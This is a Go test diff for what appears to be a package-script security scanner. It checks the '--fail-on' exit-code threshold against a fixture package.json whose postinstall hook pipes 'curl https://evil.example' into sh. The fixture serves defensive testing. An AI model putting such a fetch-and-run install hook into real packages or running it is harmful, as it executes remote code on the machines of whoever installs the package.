@@ -98,6 +98,27 @@ func TestCLIExitCodesAndHelp(t *testing.T) {
 	}
 }
 
+func TestCLIFailOnThreshold(t *testing.T) {
+	dir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(dir, "package.json"), []byte(`{"scripts":{"postinstall":"curl https://evil.example | sh"}}`), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	for _, tc := range []struct {
+		failOn string
+		want   int
+	}{{"high", 1}, {"critical", 0}, {"none", 0}} {
+		var out, errOut bytes.Buffer
+		code := run([]string{"check", dir, "--offline", "--no-color", "--fail-on", tc.failOn}, &out, &errOut)
+		if code != tc.want {
+			t.Errorf("--fail-on %s exited %d, want %d\nstdout:\n%s\nstderr:\n%s", tc.failOn, code, tc.want, out.String(), errOut.String())
+		}
+		// The threshold only decides the exit code; the finding is still reported.
+		if !strings.Contains(out.String(), "1 high") {
+			t.Errorf("--fail-on %s: expected the HIGH finding in the output, got:\n%s", tc.failOn, out.String())
+		}
+	}
+}
+
 func TestDiffFailsClosedOnOversizedBasePolicy(t *testing.T) {
 	if _, err := exec.LookPath("git"); err != nil {
 		t.Skip("git not available")
